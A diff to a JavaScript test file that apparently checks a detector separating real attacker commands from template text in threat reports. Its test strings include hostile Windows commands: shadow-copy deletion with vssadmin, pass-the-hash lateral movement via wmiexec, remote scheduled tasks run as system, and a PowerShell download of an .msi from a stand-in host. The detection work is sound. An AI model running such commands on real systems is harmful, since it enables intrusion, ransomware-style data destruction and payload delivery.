@@ -12,6 +12,7 @@ test('sentences, templates and script plumbing are not evidence', () => {
   for (const raw of [
     'PowerShell -> RunPE -> Installer -> Malicious extension',
     "PowerShell Defender Threat Severity Default Action Set to 'Allow' or 'NoAction'",
+    'C:\\Windows\\system32\\cmd.exe /C cmd.exe /c', 'rundll32 <dll>,<export>', 'cmd.exe wmiexec.exe :NTLM_HASH admin@dc_ip', 'cmd.exe /c "C:Users<user>AppDataTemp1.exe"',
     'cmd.exe /Q /c c:\\temp\\1.bat', 'cmd.exe /C {command}', 'schtasks /create', 'powershell.exe -NoProfile -ExecutionPolicy',
   ]) assert.ok(command(raw), raw)
   for (const raw of ['echo "=== SCANNING SSH PORTS ==="', 'chmod +x "$dispatcher_file"', 'docker build . -t scanner']) {
@@ -24,7 +25,7 @@ test('sentences, templates and script plumbing are not evidence', () => {
 
 test('short or awkward attacker commands survive', () => {
   for (const raw of [
-    'echo %logonserver%', 'cmd /c "vssadmin delete shadows"', 'reg add "HKLM\\SYSTEM\\x" /v Start /t REG_DWORD /d 4 /f',
+    'echo %logonserver%', 'cmd /c "vssadmin delete shadows"', 'schtasks /Create /S <ip> /U <username> /TN docker /TR <cmd> /RU system', 'reg add "HKLM\\SYSTEM\\x" /v Start /t REG_DWORD /d 4 /f',
     'WinRAR.exe a -ep1 -scul -r0 -- . "<share_1>"', 'schtasks /query /fo list /v',
     "powershell -c (New-Object Net.WebClient).DownloadFile('http://x.test/a.msi', 'a.msi')",
   ]) assert.ok(!command(raw), raw)
